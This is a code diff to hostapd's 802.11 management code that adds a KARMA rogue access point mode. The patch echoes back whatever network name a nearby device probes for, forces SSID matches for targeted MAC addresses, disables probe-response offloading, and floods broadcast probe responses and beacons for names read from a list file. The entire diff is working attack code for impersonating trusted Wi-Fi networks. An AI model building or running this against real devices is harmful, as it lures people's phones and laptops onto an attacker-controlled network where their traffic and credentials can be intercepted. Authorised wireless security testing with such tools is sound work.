@@ -14,6 +14,7 @@
 #ifndef CONFIG_NATIVE_WINDOWS
 
 #include "utils/common.h"
+#include "utils/eloop.h"
 #include "common/ieee802_11_defs.h"
 #include "common/ieee802_11_common.h"
 #include "common/hw_features_common.h"
@@ -721,6 +722,11 @@ struct probe_resp_params {
 #ifdef CONFIG_IEEE80211AX
 	u8 *cca_pos;
 #endif /* CONFIG_IEEE80211AX */
+
+#ifdef CONFIG_KARMA
+	const u8 *karma_ssid;		/* SSID from probe request to echo back */
+	size_t karma_ssid_len;
+#endif /* CONFIG_KARMA */
 };
 
 
@@ -833,11 +839,26 @@ static u8 * hostapd_probe_resp_fill_elems(struct hostapd_data *hapd,
 	hapd = hostapd_mbssid_get_tx_bss(hapd);
 	epos = pos + len;
 
-	*pos++ = WLAN_EID_SSID;
-	*pos++ = hapd->conf->ssid.ssid_len;
-	os_memcpy(pos, hapd->conf->ssid.ssid,
-		  hapd->conf->ssid.ssid_len);
-	pos += hapd->conf->ssid.ssid_len;
+#ifdef CONFIG_KARMA
+	if (hapd->conf->karma && params->karma_ssid &&
+	    params->karma_ssid_len > 0) {
+		*pos++ = WLAN_EID_SSID;
+		*pos++ = params->karma_ssid_len;
+		os_memcpy(pos, params->karma_ssid, params->karma_ssid_len);
+		pos += params->karma_ssid_len;
+		wpa_printf(MSG_DEBUG,
+			   "KARMA: Probe response with spoofed SSID '%s'",
+			   wpa_ssid_txt(params->karma_ssid,
+					params->karma_ssid_len));
+	} else
+#endif /* CONFIG_KARMA */
+	{
+		*pos++ = WLAN_EID_SSID;
+		*pos++ = hapd->conf->ssid.ssid_len;
+		os_memcpy(pos, hapd->conf->ssid.ssid,
+			  hapd->conf->ssid.ssid_len);
+		pos += hapd->conf->ssid.ssid_len;
+	}
 
 	/* Supported rates */
 	pos = hostapd_eid_supp_rates(hapd, pos);
@@ -1162,6 +1183,41 @@ fail:
 #endif /* CONFIG_IEEE80211BE */
 
 
+#ifdef CONFIG_KARMA
+static int karma_mac_allowed(struct hostapd_bss_config *conf, const u8 *addr)
+{
+	int found;
+
+	if (!conf->karma)
+		return 0;
+
+	/* No MAC list configured = allow all */
+	if (conf->num_karma_mac == 0)
+		return 1;
+
+	found = hostapd_maclist_found(conf->karma_mac_list,
+				      conf->num_karma_mac, addr, NULL);
+	if (conf->karma_mac_acl_policy == 1) {
+		/* Whitelist: only allow listed MACs */
+		if (!found) {
+			wpa_printf(MSG_DEBUG,
+				   "KARMA: MAC " MACSTR " not in whitelist, skipping",
+				   MAC2STR(addr));
+		}
+		return found;
+	} else {
+		/* Blacklist: allow all except listed MACs */
+		if (found) {
+			wpa_printf(MSG_DEBUG,
+				   "KARMA: MAC " MACSTR " in blacklist, skipping",
+				   MAC2STR(addr));
+		}
+		return !found;
+	}
+}
+#endif /* CONFIG_KARMA */
+
+
 enum ssid_match_result {
 	NO_SSID_MATCH,
 	EXACT_SSID_MATCH,
@@ -1174,12 +1230,24 @@ static enum ssid_match_result ssid_match(struct hostapd_data *hapd,
 					 const u8 *ssid_list,
 					 size_t ssid_list_len,
 					 const u8 *short_ssid_list,
-					 size_t short_ssid_list_len)
+					 size_t short_ssid_list_len,
+					 const u8 *sa)
 {
 	const u8 *pos, *end;
 	struct hostapd_iface *iface = hapd->iface;
 	int wildcard = 0;
 	size_t i, j;
+
+#ifdef CONFIG_KARMA
+	if (hapd->conf->karma && sa && karma_mac_allowed(hapd->conf, sa)) {
+		wpa_printf(MSG_DEBUG, "KARMA: SSID match override for " MACSTR
+			   " requesting '%s'",
+			   MAC2STR(sa), wpa_ssid_txt(ssid, ssid_len));
+		if (ssid_len > 0)
+			return EXACT_SSID_MATCH;
+		return WILDCARD_SSID_MATCH;
+	}
+#endif /* CONFIG_KARMA */
 
 	if (ssid_len == 0)
 		wildcard = 1;
@@ -1500,6 +1568,16 @@ void handle_probe_req(struct hostapd_data *hapd,
 		return;
 	}
 
+#ifdef CONFIG_KARMA
+	if (hapd->conf->karma && elems.ssid_len > 0) {
+		wpa_printf(MSG_INFO,
+			   "KARMA: Received probe request from " MACSTR
+			   " for SSID '%s'",
+			   MAC2STR(mgmt->sa),
+			   wpa_ssid_txt(elems.ssid, elems.ssid_len));
+	}
+#endif /* CONFIG_KARMA */
+
 	if ((!elems.ssid || !elems.supp_rates)) {
 		wpa_printf(MSG_DEBUG, "STA " MACSTR " sent probe request "
 			   "without SSID or supported rates element",
@@ -1589,7 +1667,8 @@ void handle_probe_req(struct hostapd_data *hapd,
 
 	res = ssid_match(hapd, elems.ssid, elems.ssid_len,
 			 elems.ssid_list, elems.ssid_list_len,
-			 elems.short_ssid_list, elems.short_ssid_list_len);
+			 elems.short_ssid_list, elems.short_ssid_list_len,
+			 mgmt->sa);
 	if (res == NO_SSID_MATCH && hapd->iconf->mbssid) {
 		/* If the Probe Request frame is directed to the TX BSS in an
 		 * MBSSID set, check whether the SSID is matching any of the
@@ -1604,7 +1683,8 @@ void handle_probe_req(struct hostapd_data *hapd,
 						 elems.ssid_list,
 						 elems.ssid_list_len,
 						 elems.short_ssid_list,
-						 elems.short_ssid_list_len);
+						 elems.short_ssid_list_len,
+						 mgmt->sa);
 				if (res != NO_SSID_MATCH)
 					break;
 			}
@@ -1620,6 +1700,16 @@ void handle_probe_req(struct hostapd_data *hapd,
 				   MAC2STR(mgmt->da),
 				   elems.ssid_list ? " (SSID list)" : "");
 		}
+#ifdef CONFIG_KARMA
+		if (hapd->conf->karma) {
+			wpa_printf(MSG_WARNING,
+				   "KARMA: Probe request from " MACSTR
+				   " for SSID '%s' got NO_SSID_MATCH"
+				   " (should not happen)",
+				   MAC2STR(mgmt->sa),
+				   wpa_ssid_txt(elems.ssid, elems.ssid_len));
+		}
+#endif /* CONFIG_KARMA */
 		return;
 	}
 
@@ -1744,6 +1834,38 @@ void handle_probe_req(struct hostapd_data *hapd,
 	params.known_bss = elems.mbssid_known_bss;
 	params.known_bss_len = elems.mbssid_known_bss_len;
 
+#ifdef CONFIG_KARMA
+	if (hapd->conf->karma && karma_mac_allowed(hapd->conf, mgmt->sa)) {
+		if (elems.ssid_len > 0) {
+			params.karma_ssid = elems.ssid;
+			params.karma_ssid_len = elems.ssid_len;
+			wpa_printf(MSG_INFO,
+				   "KARMA: Sending probe response to " MACSTR
+				   " with spoofed SSID '%s'",
+				   MAC2STR(mgmt->sa),
+				   wpa_ssid_txt(elems.ssid,
+						elems.ssid_len));
+			wpa_msg_ctrl(hapd->msg_ctx, MSG_INFO,
+				     KARMA_PROBE_RESP
+				     "sa=" MACSTR " spoofed_ssid=%s signal=%d",
+				     MAC2STR(mgmt->sa),
+				     wpa_ssid_txt(elems.ssid,
+						  elems.ssid_len),
+				     ssi_signal);
+		} else {
+			/* Empty/broadcast probe request — ignore it.
+			 * No point responding with our own SSID since
+			 * there is nothing to spoof. */
+			wpa_printf(MSG_DEBUG,
+				   "KARMA: Ignoring broadcast probe request "
+				   "from " MACSTR " (empty SSID)",
+				   MAC2STR(mgmt->sa));
+			hostapd_free_probe_resp_params(&params);
+			return;
+		}
+	}
+#endif /* CONFIG_KARMA */
+
 	hostapd_gen_probe_resp(hapd, &params);
 
 	hostapd_free_probe_resp_params(&params);
@@ -1793,6 +1915,14 @@ static u8 * hostapd_probe_resp_offloads(struct hostapd_data *hapd,
 	/* check probe response offloading caps and print warnings */
 	if (!(hapd->iface->drv_flags & WPA_DRIVER_FLAGS_PROBE_RESP_OFFLOAD))
 		return NULL;
+
+#ifdef CONFIG_KARMA
+	if (hapd->conf->karma) {
+		wpa_printf(MSG_INFO, "KARMA: Disabling probe response offloading "
+			   "to ensure all probe requests reach hostapd");
+		return NULL;
+	}
+#endif /* CONFIG_KARMA */
 
 #ifdef CONFIG_WPS
 	if (hapd->conf->wps_state && hapd->wps_probe_resp_ie &&
@@ -3380,5 +3510,201 @@ int ieee802_11_update_beacons(struct hostapd_iface *iface)
 
 	return ret;
 }
+
+
+#ifdef CONFIG_KARMA
+
+void karma_loud_timer(void *eloop_ctx, void *timeout_ctx)
+{
+	struct hostapd_data *hapd = eloop_ctx;
+	struct probe_resp_params params;
+	int interval_ms;
+
+	wpa_printf(MSG_INFO,
+		   "KARMA: Sending broadcast unsolicited probe response"
+		   " with SSID '%s'",
+		   wpa_ssid_txt(hapd->conf->ssid.ssid,
+				hapd->conf->ssid.ssid_len));
+
+	os_memset(&params, 0, sizeof(params));
+	/* params.req = NULL → broadcast DA in hostapd_gen_probe_resp */
+
+	hostapd_gen_probe_resp(hapd, &params);
+	if (params.resp) {
+		hostapd_drv_send_mlme(hapd, params.resp, params.resp_len, 1,
+				      NULL, 0, 0);
+		os_free(params.resp);
+	}
+	hostapd_free_probe_resp_params(&params);
+
+	interval_ms = hapd->conf->karma_loud_interval > 0 ?
+		hapd->conf->karma_loud_interval : 500;
+	eloop_register_timeout(0, interval_ms * 1000,
+			       karma_loud_timer, hapd, NULL);
+}
+
+
+int karma_load_ssid_list(struct hostapd_data *hapd)
+{
+	FILE *f;
+	char buf[SSID_MAX_LEN + 2];
+	size_t count = 0;
+	size_t capacity = 16;
+
+	if (!hapd->conf->karma_ssid_list_file)
+		return -1;
+
+	f = fopen(hapd->conf->karma_ssid_list_file, "r");
+	if (!f) {
+		wpa_printf(MSG_ERROR,
+			   "KARMA: Failed to open SSID list file '%s'",
+			   hapd->conf->karma_ssid_list_file);
+		return -1;
+	}
+
+	hapd->karma_ssid_list = os_calloc(capacity, sizeof(char *));
+	hapd->karma_ssid_lens = os_calloc(capacity, sizeof(size_t));
+	if (!hapd->karma_ssid_list || !hapd->karma_ssid_lens) {
+		fclose(f);
+		return -1;
+	}
+
+	while (fgets(buf, sizeof(buf), f)) {
+		size_t len = os_strlen(buf);
+
+		/* Strip trailing newline */
+		while (len > 0 && (buf[len - 1] == '\n' ||
+				   buf[len - 1] == '\r'))
+			len--;
+
+		if (len == 0 || buf[0] == '#')
+			continue;
+
+		if (len > SSID_MAX_LEN) {
+			wpa_printf(MSG_WARNING,
+				   "KARMA: SSID too long, truncating: '%s'",
+				   buf);
+			len = SSID_MAX_LEN;
+		}
+
+		/* Grow arrays if needed */
+		if (count >= capacity) {
+			char **new_list;
+			size_t *new_lens;
+
+			capacity *= 2;
+			new_list = os_realloc_array(hapd->karma_ssid_list,
+						    capacity, sizeof(char *));
+			new_lens = os_realloc_array(hapd->karma_ssid_lens,
+						    capacity, sizeof(size_t));
+			if (!new_list || !new_lens) {
+				fclose(f);
+				return -1;
+			}
+			hapd->karma_ssid_list = new_list;
+			hapd->karma_ssid_lens = new_lens;
+		}
+
+		hapd->karma_ssid_list[count] = os_memdup(buf, len);
+		hapd->karma_ssid_lens[count] = len;
+		if (!hapd->karma_ssid_list[count]) {
+			fclose(f);
+			return -1;
+		}
+		count++;
+	}
+
+	fclose(f);
+	hapd->karma_ssid_count = count;
+	hapd->karma_ssid_idx = 0;
+
+	wpa_printf(MSG_INFO, "KARMA: Loaded %zu SSIDs from '%s'",
+		   count, hapd->conf->karma_ssid_list_file);
+	return 0;
+}
+
+
+void karma_free_ssid_list(struct hostapd_data *hapd)
+{
+	size_t i;
+
+	if (hapd->karma_ssid_list) {
+		for (i = 0; i < hapd->karma_ssid_count; i++)
+			os_free(hapd->karma_ssid_list[i]);
+		os_free(hapd->karma_ssid_list);
+		hapd->karma_ssid_list = NULL;
+	}
+	os_free(hapd->karma_ssid_lens);
+	hapd->karma_ssid_lens = NULL;
+	hapd->karma_ssid_count = 0;
+}
+
+
+void karma_ssid_beacon_timer(void *eloop_ctx, void *timeout_ctx)
+{
+	struct hostapd_data *hapd = eloop_ctx;
+	struct ieee80211_mgmt *beacon;
+	u8 *pos;
+	size_t beacon_len;
+	const char *ssid;
+	size_t ssid_len;
+
+	if (hapd->karma_ssid_count == 0)
+		return;
+
+	ssid = hapd->karma_ssid_list[hapd->karma_ssid_idx];
+	ssid_len = hapd->karma_ssid_lens[hapd->karma_ssid_idx];
+
+	/* Advance to next SSID for next iteration */
+	hapd->karma_ssid_idx = (hapd->karma_ssid_idx + 1) %
+		hapd->karma_ssid_count;
+
+	/*
+	 * Build a minimal beacon frame:
+	 * MAC header + beacon body + SSID IE + supported rates + DS params
+	 * Allocate enough for all of these.
+	 */
+	beacon_len = sizeof(struct ieee80211_mgmt) + 256;
+	beacon = os_zalloc(beacon_len);
+	if (!beacon)
+		return;
+
+	beacon->frame_control = IEEE80211_FC(WLAN_FC_TYPE_MGMT,
+					     WLAN_FC_STYPE_BEACON);
+	os_memset(beacon->da, 0xff, ETH_ALEN);
+	os_memcpy(beacon->sa, hapd->own_addr, ETH_ALEN);
+	os_memcpy(beacon->bssid, hapd->own_addr, ETH_ALEN);
+	beacon->u.beacon.beacon_int =
+		host_to_le16(hapd->iconf->beacon_int);
+	beacon->u.beacon.capab_info =
+		host_to_le16(hostapd_own_capab_info(hapd));
+
+	pos = beacon->u.beacon.variable;
+
+	/* SSID IE */
+	*pos++ = WLAN_EID_SSID;
+	*pos++ = ssid_len;
+	os_memcpy(pos, ssid, ssid_len);
+	pos += ssid_len;
+
+	/* Supported rates */
+	pos = hostapd_eid_supp_rates(hapd, pos);
+
+	/* DS Params */
+	pos = hostapd_eid_ds_params(hapd, pos);
+
+	beacon_len = pos - (u8 *) beacon;
+
+	wpa_printf(MSG_DEBUG, "KARMA: Sending beacon for SSID '%s'",
+		   wpa_ssid_txt((const u8 *) ssid, ssid_len));
+
+	hostapd_drv_send_mlme(hapd, beacon, beacon_len, 1, NULL, 0, 0);
+	os_free(beacon);
+
+	/* Re-register timer — send one beacon per 100ms per SSID */
+	eloop_register_timeout(0, 100000, karma_ssid_beacon_timer, hapd, NULL);
+}
+
+#endif /* CONFIG_KARMA */
 
 #endif /* CONFIG_NATIVE_WINDOWS */
